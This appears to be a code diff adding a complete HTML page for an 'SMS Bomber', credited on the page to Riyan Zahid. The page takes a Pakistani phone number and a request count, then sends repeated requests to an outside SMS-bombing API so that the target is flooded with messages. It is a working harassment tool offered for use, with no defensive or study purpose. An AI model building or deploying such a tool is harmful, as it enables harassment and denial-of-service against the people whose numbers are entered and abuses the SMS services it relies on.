@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>🟪 Neon SMS Bomber 🚀</title>
+<!-- Tailwind CSS CDN -->
+<link href="https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css" rel="stylesheet" />
+
+<style>
+body {
+  height: 100vh;
+  margin: 0;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  font-family: "Arial", sans-serif;
+  background: linear-gradient(270deg, #ff00cc, #00ffee, #ffcc00, #ff00cc);
+  background-size: 600% 600%;
+  animation: gradientAnimation 15s ease infinite;
+}
+
+@keyframes gradientAnimation {
+  0% {background-position: 0% 50%;}
+  50% {background-position: 100% 50%;}
+  100% {background-position: 0% 50%;}
+}
+
+.neon-text {
+  font-size: 2.5rem;
+  font-weight: bold;
+  color: #fff;
+  text-shadow: 0 0 5px #fff, 0 0 10px #fff, 0 0 20px #ff00cc, 0 0 40px #ff00cc;
+}
+
+.card {
+  background: rgba(0, 0, 0, 0.4);
+  padding: 2rem;
+  border-radius: 1.5rem;
+  box-shadow: 0 0 40px rgba(255, 255, 255, 0.2);
+  max-width: 400px;
+  width: 90%;
+}
+</style>
+</head>
+<body>
+
+<div class="card max-w-xl w-full text-center">
+  <!-- Heading ko change kar diya -->
+  <h1 class="neon-text mb-4">🌟 SMS Bomber powered by Riyan Zahid 🌟</h1>
+
+  <!-- Number Input -->
+  <div class="mb-4 text-left">
+    <label for="mobile" class="block mb-2 text-sm text-white font-semibold">Enter Number</label>
+    <input id="mobile" type="text" placeholder="e.g., 923001234567" required
+      class="w-full p-3 rounded-lg border border-gray-300 focus:outline-none focus:ring-2 focus:ring-purple-500 focus:border-transparent text-black" />
+  </div>
+
+  <!-- Request Count -->
+  <div class="mb-4 text-left">
+    <label for="count" class="block mb-2 text-sm text-white font-semibold">Number of Requests</label>
+    <input id="count" type="number" min="1" max="20" value="1"
+      class="w-full p-3 rounded-lg border border-gray-300 focus:outline-none focus:ring-2 focus:ring-purple-500 focus:border-transparent text-black" />
+  </div>
+
+  <!-- Send Button -->
+  <button id="sendBtn" class="w-full bg-purple-600 hover:bg-purple-700 text-white font-semibold p-3 rounded-lg shadow-lg transition-transform transform hover:scale-105 focus:outline-none focus:ring-4 focus:ring-purple-300">
+    🚀 Send Requests
+  </button>
+
+  <!-- Log Area -->
+  <div class="mt-4 h-40 overflow-y-auto bg-black bg-opacity-50 p-3 rounded-lg text-white text-sm" id="log"></div>
+  <!-- Status -->
+  <div class="mt-2" id="status"></div>
+</div>
+
+<script>
+const apiBaseUrl = 'https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php';
+
+document.getElementById('sendBtn').onclick = () => {
+  const mobile = document.getElementById('mobile').value.trim();
+  const count = parseInt(document.getElementById('count').value);
+  const log = document.getElementById('log');
+  const status = document.getElementById('status');
+
+  log.innerHTML = '';
+  status.innerHTML = '';
+
+  // Validation: start with 92, total 11 digits
+  if (!/^92\d{9}$/.test(mobile)) {
+    alert('Please enter a valid number starting with 92...');
+    return;
+  }
+
+  let successCount = 0;
+  let failCount = 0;
+  let completed = 0;
+
+  const sendRequest = () => {
+    log.innerHTML += `<p class="animate-fadeIn">🚀 Sending to ${mobile}...</p>`;
+    const url = `${apiBaseUrl}?number=${encodeURIComponent(mobile)}`;
+    fetch(url)
+      .then(res => res.json())
+      .then(data => {
+        log.innerHTML += `<pre class="animate-fadeIn">${JSON.stringify(data, null, 2)}</pre>`;
+        if (data.success || data.status === 'success') {
+          successCount++;
+        } else {
+          failCount++;
+        }
+      })
+      .catch(err => {
+        log.innerHTML += `<p class="animate-fadeIn text-red-400">Error: ${err}</p>`;
+        failCount++;
+      })
+      .finally(() => {
+        completed++;
+        if (completed === count) {
+          status.innerHTML = `<p class="text-green-400 font-semibold">${successCount} Success, ${failCount} Failed</p>`;
+        }
+      });
+  };
+
+  for (let i = 0; i < count; i++) {
+    sendRequest();
+  }
+};
+</script>
+
+</body>
+</html>
